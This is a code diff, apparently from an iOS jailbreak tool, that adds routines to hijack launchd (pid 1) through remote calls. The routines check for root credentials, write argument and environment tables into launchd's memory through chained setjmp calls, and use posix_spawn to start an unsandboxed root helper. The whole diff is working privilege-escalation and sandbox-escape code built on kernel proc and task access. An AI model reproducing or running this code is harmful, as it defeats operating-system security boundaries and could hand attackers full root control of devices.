@@ -1506,7 +1506,10 @@ static BOOL TerminusRCLaunchdPayload(TerminusRCSession *s, NSString **detail)
     return YES;
 }
 
-static BOOL TerminusRCRunLaunchd(uint64_t launchdProc, uint64_t launchdTask, NSString **detail)
+typedef BOOL (^TerminusRCPayloadBlock)(TerminusRCSession *s, NSString **detail);
+
+static BOOL TerminusRCRunLaunchdWithPayload(uint64_t launchdProc, uint64_t launchdTask,
+                                            TerminusRCPayloadBlock payload, NSString **detail)
 {
     TerminusProgress(@"APP rc launchd begin");
     *detail = @"";
@@ -1655,7 +1658,7 @@ static BOOL TerminusRCRunLaunchd(uint64_t launchdProc, uint64_t launchdTask, NSS
             BOOL ok = NO;
             if (pidSeen == 1) {
                 TerminusProgress(@"APP rc launchd entered pid=1 context");
-                ok = TerminusRCLaunchdPayload(&s, detail);
+                ok = payload ? payload(&s, detail) : NO;
             } else {
                 if (detail) *detail = [NSString stringWithFormat:@"entry pid mismatch 0x%llx idx=%d", pidSeen, idx];
             }
@@ -1694,6 +1697,167 @@ static BOOL TerminusRCRunLaunchd(uint64_t launchdProc, uint64_t launchdTask, NSS
     if (lastWhy.length && (!*detail || !(*detail).length)) *detail = lastWhy;
     if (!*detail || !(*detail).length) *detail = @"no launchd workqueue thread accepted the entry";
     return NO;
+}
+
+static BOOL TerminusRCRunLaunchd(uint64_t launchdProc, uint64_t launchdTask, NSString **detail)
+{
+    TerminusRCPayloadBlock payload = ^BOOL(TerminusRCSession *s, NSString **why) {
+        return TerminusRCLaunchdPayload(s, why);
+    };
+    return TerminusRCRunLaunchdWithPayload(launchdProc, launchdTask, payload, detail);
+}
+
+static size_t TerminusRCTablePutString(char *table, size_t capacity, size_t *offset, const char *string)
+{
+    if (!string) return (size_t)-1;
+    size_t start = (*offset + 7) & ~(size_t)7;
+    size_t needed = strlen(string) + 1;
+    if (start + needed > capacity) return (size_t)-1;
+    memcpy(table + start, string, needed);
+    *offset = start + needed;
+    return start;
+}
+
+static size_t TerminusRCTablePutWords(char *table, size_t capacity, size_t *offset,
+                                      const uint64_t *words, size_t count)
+{
+    size_t start = (*offset + 7) & ~(size_t)7;
+    if (start + count * sizeof(uint64_t) > capacity) return (size_t)-1;
+    memcpy(table + start, words, count * sizeof(uint64_t));
+    *offset = start + count * sizeof(uint64_t);
+    return start;
+}
+
+// Runs inside launchd (pid 1, uid 0): posix_spawn(helperPath, [helperPath, command, configPath]).
+// The child is a root, unsandboxed process that does the filesystem setup.
+static BOOL TerminusRCLaunchdSpawnPayload(TerminusRCSession *s, NSString *helperPath,
+                                          NSString *command, NSString *configPath,
+                                          int *pidOut, NSString **detail)
+{
+    uint64_t getuidFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "getuid");
+    uint64_t geteuidFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "geteuid");
+    uint64_t getgidFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "getgid");
+    uint64_t mallocFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "malloc");
+    uint64_t setjmpFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "setjmp");
+    if (!setjmpFn) setjmpFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "_setjmp");
+    uint64_t posixSpawnFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "posix_spawn");
+    if (!getuidFn || !geteuidFn || !getgidFn || !mallocFn || !setjmpFn || !posixSpawnFn) {
+        *detail = @"spawn payload dlsym failed";
+        return NO;
+    }
+
+    BOOL clean = NO;
+    uint64_t uid = TerminusRCSessionCall(s, getuidFn, NULL, 0, NULL, 0, 4000, &clean);
+    BOOL uidClean = clean;
+    uint64_t euid = clean ? TerminusRCSessionCall(s, geteuidFn, NULL, 0, NULL, 0, 4000, &clean) : 0;
+    BOOL euidClean = clean;
+    uint64_t gid = clean ? TerminusRCSessionCall(s, getgidFn, NULL, 0, NULL, 0, 4000, &clean) : 0;
+    TerminusProgress([NSString stringWithFormat:
+        @"APP rc spawn creds uid=0x%llx euid=0x%llx gid=0x%llx clean=%d/%d/%d",
+        uid, euid, gid, uidClean, euidClean, clean]);
+    if (!uidClean || !euidClean || !clean || uid != 0 || euid != 0) {
+        *detail = [NSString stringWithFormat:@"launchd creds not root uid=0x%llx euid=0x%llx", uid, euid];
+        return NO;
+    }
+
+    uint64_t buf = TerminusRCSessionCall(s, mallocFn, (uint64_t[]){0x800}, 1, NULL, 0, 5000, &clean);
+    TerminusProgress([NSString stringWithFormat:@"APP rc spawn malloc=0x%llx clean=%d", buf, clean]);
+    if (!clean || !buf || (buf >> 48) != 0xffff) {
+        *detail = [NSString stringWithFormat:@"remote malloc failed buf=0x%llx clean=%d", buf, clean];
+        return NO;
+    }
+
+    const char *helperC = helperPath.fileSystemRepresentation;
+    const char *commandC = command.UTF8String;
+    const char *configC = configPath.fileSystemRepresentation;
+    const char *pathEnv = "PATH=/var/jb/usr/bin:/var/jb/usr/sbin:/var/jb/bin:/var/jb/sbin:/usr/bin:/usr/sbin:/bin:/sbin";
+    const char *homeEnv = "HOME=/var/root";
+    char table[0x600];
+    memset(table, 0, sizeof(table));
+    size_t length = 0;
+    size_t helperOff = TerminusRCTablePutString(table, sizeof(table), &length, helperC);
+    size_t commandOff = TerminusRCTablePutString(table, sizeof(table), &length, commandC);
+    size_t configOff = TerminusRCTablePutString(table, sizeof(table), &length, configC);
+    size_t pathEnvOff = TerminusRCTablePutString(table, sizeof(table), &length, pathEnv);
+    size_t homeEnvOff = TerminusRCTablePutString(table, sizeof(table), &length, homeEnv);
+    if (helperOff == (size_t)-1 || commandOff == (size_t)-1 || configOff == (size_t)-1 ||
+        pathEnvOff == (size_t)-1 || homeEnvOff == (size_t)-1) {
+        *detail = @"spawn table overflow (strings)";
+        return NO;
+    }
+    uint64_t argvWords[4] = { buf + helperOff, buf + commandOff, buf + configOff, 0 };
+    size_t argvOff = TerminusRCTablePutWords(table, sizeof(table), &length, argvWords, 4);
+    uint64_t envpWords[3] = { buf + pathEnvOff, buf + homeEnvOff, 0 };
+    size_t envpOff = TerminusRCTablePutWords(table, sizeof(table), &length, envpWords, 3);
+    uint64_t zeroPid[1] = { 0 };
+    size_t pidOff = TerminusRCTablePutWords(table, sizeof(table), &length, zeroPid, 1);
+    if (argvOff == (size_t)-1 || envpOff == (size_t)-1 || pidOff == (size_t)-1) {
+        *detail = @"spawn table overflow (vectors)";
+        return NO;
+    }
+
+    int spills = (int)((length + TRC_SPILL_BYTES - 1) / TRC_SPILL_BYTES);
+    TerminusProgress([NSString stringWithFormat:
+        @"APP rc spawn table len=%zu spills=%d helperOff=%zu commandOff=%zu configOff=%zu argvOff=%zu envpOff=%zu pidOff=%zu",
+        length, spills, helperOff, commandOff, configOff, argvOff, envpOff, pidOff]);
+    if (spills < 1 || spills > 12) {
+        *detail = @"bad spill count";
+        return NO;
+    }
+    for (int i = 0; i < spills; i++) {
+        uint64_t data[10] = {0};
+        size_t chunk = length - (size_t)i * TRC_SPILL_BYTES;
+        if (chunk > TRC_SPILL_BYTES) chunk = TRC_SPILL_BYTES;
+        memcpy(data, table + (size_t)i * TRC_SPILL_BYTES, chunk);
+        uint64_t ret = TerminusRCSessionCall(s, setjmpFn,
+            (uint64_t[]){ buf + (uint64_t)i * TRC_SPILL_STRIDE }, 1,
+            data, 10, 5000, &clean);
+        TerminusProgress([NSString stringWithFormat:@"APP rc spawn setjmp[%d] ret=0x%llx clean=%d", i, ret, clean]);
+        if (!clean) {
+            *detail = [NSString stringWithFormat:@"setjmp call %d failed", i];
+            return NO;
+        }
+    }
+
+    uint64_t spawnRet = TerminusRCSessionCall(s, posixSpawnFn,
+        (uint64_t[]){ buf + pidOff, buf + helperOff, 0, 0, buf + argvOff, buf + envpOff }, 6,
+        NULL, 0, 15000, &clean);
+    uint64_t childPid = TerminusRCRead64(buf + pidOff);
+    TerminusProgress([NSString stringWithFormat:
+        @"APP rc spawn posix_spawn ret=0x%llx clean=%d childPid=0x%llx", spawnRet, clean, childPid]);
+    if (!clean || spawnRet != 0) {
+        *detail = [NSString stringWithFormat:@"posix_spawn ret=0x%llx clean=%d", spawnRet, clean];
+        return NO;
+    }
+    if (pidOut) *pidOut = (int)childPid;
+    *detail = [NSString stringWithFormat:@"launchd spawned %@ (pid=%llu)", helperPath.lastPathComponent, childPid];
+    return YES;
+}
+
+static BOOL TerminusRCSpawnRootHelper(NSString *helperPath, NSString *command, NSString *configPath,
+                                      int *pidOut, NSString **detail)
+{
+    TerminusProgress(@"APP rc spawn root helper begin");
+    *detail = @"";
+    if (pidOut) *pidOut = -1;
+    uint64_t launchdProc = proc_find(1);
+    uint64_t launchdTask = launchdProc ? proc_task(launchdProc) : 0;
+    TerminusProgress([NSString stringWithFormat:
+        @"APP rc spawn helper launchd proc=0x%llx task=0x%llx path=%@", launchdProc, launchdTask, helperPath]);
+    if (!launchdProc || !launchdTask) {
+        *detail = @"cannot resolve launchd proc or task";
+        return NO;
+    }
+    __block int pid = -1;
+    TerminusRCPayloadBlock payload = ^BOOL(TerminusRCSession *s, NSString **why) {
+        return TerminusRCLaunchdSpawnPayload(s, helperPath, command, configPath, &pid, why);
+    };
+    NSString *why = nil;
+    BOOL ok = TerminusRCRunLaunchdWithPayload(launchdProc, launchdTask, payload, &why);
+    if (pidOut) *pidOut = pid;
+    *detail = why.length ? why : (ok ? @"ok" : @"unknown");
+    TerminusProgress([NSString stringWithFormat:@"APP rc spawn root helper %@ pid=%d detail=%@", ok ? @"PASS" : @"FAIL", pid, *detail]);
+    return ok;
 }
 
 static BOOL TerminusRunWritableRemoteCall(uint64_t launchdProc, uint64_t launchdTask, NSString **detail)
